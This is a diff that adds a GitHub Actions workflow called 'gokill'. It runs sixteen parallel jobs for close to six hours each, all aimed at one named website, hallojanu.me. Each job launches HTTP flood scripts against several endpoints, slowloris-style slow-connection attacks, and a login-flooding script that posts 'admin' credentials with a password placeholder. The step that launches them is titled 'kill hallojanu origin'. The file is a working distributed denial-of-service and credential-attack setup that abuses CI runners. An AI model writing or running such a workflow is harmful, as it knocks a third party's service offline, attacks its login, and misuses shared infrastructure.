@@ -1,0 +1,31 @@
+name: gokill
+
+on:
+  workflow_dispatch:
+
+jobs:
+  kill:
+    runs-on: ubuntu-latest
+    timeout-minutes: 355
+    strategy:
+      max-parallel: 16
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version: 20
+      - name: source ip
+        run: |
+          echo "runner ip: $(curl -s https://api.ipify.org)"
+          ulimit -n 65535 || true
+      - name: kill hallojanu origin
+        run: |
+          node flood.mjs https://hallojanu.me/api/projects -c 6000 -z 19800 --no-keepalive &
+          node flood.mjs https://hallojanu.me/api/health -c 4000 -z 19800 --no-keepalive &
+          node flood.mjs https://hallojanu.me/ -c 5000 -z 19800 --no-keepalive &
+          node burn.mjs https://hallojanu.me/api/auth/login '{"username":"admin","password":"%p"}' -c 3000 -z 19800 &
+          python3 slow.py https://hallojanu.me/ -c 10000 &
+          python3 slow.py https://hallojanu.me/api/health -c 6000 &
+          wait
